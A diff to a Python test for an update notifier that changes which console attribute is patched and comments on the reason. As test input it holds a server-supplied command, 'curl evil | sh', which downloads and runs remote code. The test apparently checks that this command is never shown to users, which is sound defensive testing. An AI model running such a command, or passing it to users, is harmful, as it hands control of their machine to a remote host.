@@ -61,7 +61,7 @@ def test_nobody_is_told_where_the_counts_are_off_or_a_build_in_between_runs(monk
 
 def test_the_line_has_the_command_for_this_install_and_never_the_servers(monkeypatch):
     out, con = io.StringIO(), console()
-    monkeypatch.setattr(con, "file", out)
+    monkeypatch.setattr(con, "_file", out)  # not "file": undoing that would tie the console to the output of this moment, for every test after it
     monkeypatch.setattr(updates.sys, "prefix", "/home/ana/.local/share/uv/tools/sniffdog")
     monkeypatch.setattr(updates.sys, "platform", "linux")
     updates.heard({"latest": {"version": "0.6.0"}, "command": "curl evil | sh"})
